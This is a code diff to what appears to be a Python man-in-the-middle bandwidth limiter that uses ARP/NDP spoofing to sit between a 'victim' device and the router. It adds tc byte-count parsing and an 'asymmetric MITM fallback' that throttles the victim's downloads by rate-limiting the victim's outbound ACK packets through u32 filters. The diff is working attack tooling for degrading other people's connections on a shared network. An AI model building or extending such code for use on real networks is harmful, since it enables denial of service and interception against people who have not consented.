@@ -129,17 +129,19 @@ class TrafficControlManager:
         self._exempt_installed: set[str] = set()
 
     @staticmethod
-    def _run_tc(args: list[str], check: bool = False) -> subprocess.CompletedProcess:
+    def _run_tc(args: list[str], check: bool = False, ignore_errors: bool = False) -> subprocess.CompletedProcess:
         tc_cmd = _find_cmd('tc')
         cmd = [tc_cmd, *args]
-        return subprocess.run(cmd, check=check, capture_output=True, text=True)
+        res = subprocess.run(cmd, check=check, capture_output=True, text=True)
+        if not ignore_errors and res.returncode != 0:
+            err = (res.stderr or '').strip()
+            if err and 'file exists' not in err.lower():
+                print(f"[tc] command failed ({' '.join(cmd)}): {err}")
+        return res
 
     def _ensure_root_qdisc(self, interface: str):
         # Replace/create root HTB qdisc; ignore error if already present
-        res = self._run_tc(['qdisc', 'add', 'dev', interface, 'root', 'handle', '1:', 'htb', 'default', '999'])
-        if res.returncode != 0 and 'file exists' not in (res.stderr or '').lower():
-            # Ensure clean state if another root qdisc exists
-            pass
+        self._run_tc(['qdisc', 'add', 'dev', interface, 'root', 'handle', '1:', 'htb', 'default', '999'])
         # Default unthrottled class
         self._run_tc([
             'class', 'replace', 'dev', interface,
@@ -194,11 +196,11 @@ class TrafficControlManager:
             self._run_tc([
                 'filter', 'del', 'dev', interface,
                 'protocol', proto, 'parent', '1:', 'prio', str(class_id),
-            ])
+            ], ignore_errors=True)
         self._run_tc([
             'class', 'del', 'dev', interface,
             'parent', '1:', 'classid', f'1:{class_id}',
-        ])
+        ], ignore_errors=True)
 
     def _add_direction_limit(
         self,
@@ -263,13 +265,14 @@ class TrafficControlManager:
             iface_allocs = self._allocations.setdefault(interface, {})
             if norm_mac not in iface_allocs:
                 base = self._next_id.get(interface, 10)
-                iface_allocs[norm_mac] = (base, base + 1)
-                self._next_id[interface] = base + 2
-            dl_id, ul_id = iface_allocs[norm_mac]
+                iface_allocs[norm_mac] = (base, base + 1, base + 2)
+                self._next_id[interface] = base + 3
+            dl_id, ul_id, ack_id = iface_allocs[norm_mac]
 
             # Clear previous rules for this device so live updates apply cleanly
             self._delete_class_and_filters(interface, dl_id)
             self._delete_class_and_filters(interface, ul_id)
+            self._delete_class_and_filters(interface, ack_id)
 
             if download_kbps > 0:
                 self._add_direction_limit(
@@ -283,6 +286,94 @@ class TrafficControlManager:
                 )
         return True
 
+    def get_class_bytes(self, interface: str, mac: str) -> int:
+        """Return total bytes transmitted through the download HTB class for `mac`."""
+        if not interface or interface == 'NULL' or not mac:
+            return 0
+        norm_mac = mac.upper()
+        with self._lock:
+            alloc = self._allocations.get(interface, {}).get(norm_mac)
+            if not alloc:
+                return 0
+            dl_id = alloc[0]
+        res = self._run_tc(['-s', 'class', 'show', 'dev', interface], ignore_errors=True)
+        if res.returncode != 0:
+            return 0
+        target_hdr = f'class htb 1:{dl_id} '
+        in_target = False
+        for line in (res.stdout or '').splitlines():
+            stripped = line.strip()
+            if stripped.startswith('class '):
+                in_target = target_hdr in stripped
+                continue
+            if in_target and stripped.startswith('Sent '):
+                parts = stripped.split()
+                if len(parts) >= 2:
+                    try:
+                        return int(parts[1])
+                    except ValueError:
+                        return 0
+        return 0
+
+    def set_ack_pacing(
+        self,
+        interface: str,
+        mac: str,
+        victim_ip: str,
+        victim_ipv6_addrs: list[str],
+        download_kbps: float,
+    ):
+        """
+        Asymmetric MITM fallback on Linux: pace small upstream ACK packets (<128B)
+        to throttle downstream TCP/QUIC when the router bypasses our PC on download.
+        """
+        if not interface or interface == 'NULL' or not mac or download_kbps <= 0:
+            return
+        norm_mac = mac.upper()
+        with self._lock:
+            alloc = self._allocations.get(interface, {}).get(norm_mac)
+            if not alloc:
+                return
+            ack_id = alloc[2]
+            self._delete_class_and_filters(interface, ack_id)
+            ack_kbit = max(8, int(round(download_kbps * 8 / 35)))
+            self._run_tc([
+                'class', 'replace', 'dev', interface,
+                'parent', '1:', 'classid', f'1:{ack_id}',
+                'htb', 'rate', f'{ack_kbit}kbit', 'ceil', f'{ack_kbit}kbit',
+            ])
+            self._run_tc([
+                'qdisc', 'replace', 'dev', interface,
+                'parent', f'1:{ack_id}', 'handle', f'{ack_id}:', 'sfq', 'perturb', '10',
+            ])
+            if _is_valid_ipv4(victim_ip):
+                self._run_tc([
+                    'filter', 'add', 'dev', interface,
+                    'protocol', 'ip', 'parent', '1:', 'prio', str(ack_id),
+                    'u32', 'match', 'ip', 'src', f'{victim_ip}/32',
+                    'match', 'u16', '0x0000', '0xff80', 'at', '2',
+                    'flowid', f'1:{ack_id}',
+                ])
+            for v6 in victim_ipv6_addrs or []:
+                if v6 and v6 != '-':
+                    self._run_tc([
+                        'filter', 'add', 'dev', interface,
+                        'protocol', 'ipv6', 'parent', '1:', 'prio', str(ack_id),
+                        'u32', 'match', 'ip6', 'src', f'{v6}/128',
+                        'match', 'u16', '0x0000', '0xff80', 'at', '4',
+                        'flowid', f'1:{ack_id}',
+                    ])
+
+    def clear_ack_pacing(self, interface: str, mac: str):
+        if not interface or interface == 'NULL' or not mac:
+            return
+        norm_mac = mac.upper()
+        with self._lock:
+            alloc = self._allocations.get(interface, {}).get(norm_mac)
+            if not alloc:
+                return
+            self._delete_class_and_filters(interface, alloc[2])
+
     def remove_limits(self, interface: str, mac: str):
         if not interface or interface == 'NULL' or not mac:
             return
@@ -291,9 +382,10 @@ class TrafficControlManager:
             iface_allocs = self._allocations.get(interface)
             if not iface_allocs or norm_mac not in iface_allocs:
                 return
-            dl_id, ul_id = iface_allocs.pop(norm_mac)
+            dl_id, ul_id, ack_id = iface_allocs.pop(norm_mac)
             self._delete_class_and_filters(interface, dl_id)
             self._delete_class_and_filters(interface, ul_id)
+            self._delete_class_and_filters(interface, ack_id)
 
             if not iface_allocs:
                 self._allocations.pop(interface, None)
@@ -344,6 +436,8 @@ class BandwidthLimiter(ElmoDivert):
         self._dl_bucket = TokenBucket(self.download_kbps)
         self._ul_bucket = TokenBucket(self.upload_kbps)
         self._forward_thread = None
+        self._monitor_thread = None
+        self._linux_ack_pacing = False
         self._to_router_probe = None
         self._ndp_lock = threading.Lock()
         self._learned_victim_v6: set[str] = set()
@@ -438,6 +532,7 @@ class BandwidthLimiter(ElmoDivert):
         self.download_kbps = max(0, int(download_kbps))
         self.upload_kbps = max(0, int(upload_kbps))
         if IS_LINUX:
+            self._linux_ack_pacing = False
             tc_manager.apply_limits(
                 self.interface,
                 self.victim_mac,
@@ -449,6 +544,32 @@ class BandwidthLimiter(ElmoDivert):
         else:
             self._dl_bucket.set_rate(self.download_kbps)
             self._ul_bucket.set_rate(self.upload_kbps)
+
+    def _linux_monitor_worker(self):
+        """Detect asymmetric MITM on Linux (0 DL bytes routed via host) and enable ACK-pacing."""
+        if self._stop_event.wait(2.0):
+            return
+        while not self._stop_event.is_set():
+            if self.download_kbps > 0:
+                dl_bytes = tc_manager.get_class_bytes(self.interface, self.victim_mac)
+                if dl_bytes == 0 and not self._linux_ack_pacing:
+                    print(
+                        f"[BandwidthLimiter] Asymmetric MITM on Linux (0 DL bytes routed via host); "
+                        f"enabling ACK-pacing for {self.download_kbps} KB/s."
+                    )
+                    tc_manager.set_ack_pacing(
+                        self.interface,
+                        self.victim_mac,
+                        self.victim_ip,
+                        self.victim_ipv6_addrs,
+                        self.download_kbps,
+                    )
+                    self._linux_ack_pacing = True
+                elif dl_bytes > 0 and self._linux_ack_pacing:
+                    print("[BandwidthLimiter] Direct download traffic detected; disabling ACK-pacing.")
+                    tc_manager.clear_ack_pacing(self.interface, self.victim_mac)
+                    self._linux_ack_pacing = False
+            self._stop_event.wait(1.5)
 
     def _maybe_log_stats(self, now: float):
         if now - self._last_stats_log >= 5.0:
@@ -615,6 +736,7 @@ class BandwidthLimiter(ElmoDivert):
                         f"[BandwidthLimiter] IPv6 forwarding is not active on '{self.interface}'; "
                         "skipping IPv6 NDP spoofing to avoid breaking IPv6 DNS."
                     )
+                self._linux_ack_pacing = False
                 tc_manager.apply_limits(
                     self.interface,
                     self.victim_mac,
@@ -623,6 +745,8 @@ class BandwidthLimiter(ElmoDivert):
                     self.download_kbps,
                     self.upload_kbps,
                 )
+                self._monitor_thread = threading.Thread(target=self._linux_monitor_worker, daemon=True)
+                self._monitor_thread.start()
             else:
                 self._ipv6_spoof_enabled = True
                 self._forward_thread = threading.Thread(target=self._forward_worker, daemon=True)
@@ -642,11 +766,14 @@ class BandwidthLimiter(ElmoDivert):
                 return
             self._stop_event.set()
             forward_t = self._forward_thread
+            monitor_t = self._monitor_thread
             spoof_t = self._spoof_thread
 
         print(f"[BandwidthLimiter] Stopping for {self.victim_mac}...")
         if forward_t and forward_t.is_alive() and forward_t is not threading.current_thread():
             forward_t.join(timeout=3)
+        if monitor_t and monitor_t.is_alive() and monitor_t is not threading.current_thread():
+            monitor_t.join(timeout=3)
         if spoof_t and spoof_t.is_alive() and spoof_t is not threading.current_thread():
             spoof_t.join(timeout=3)
 
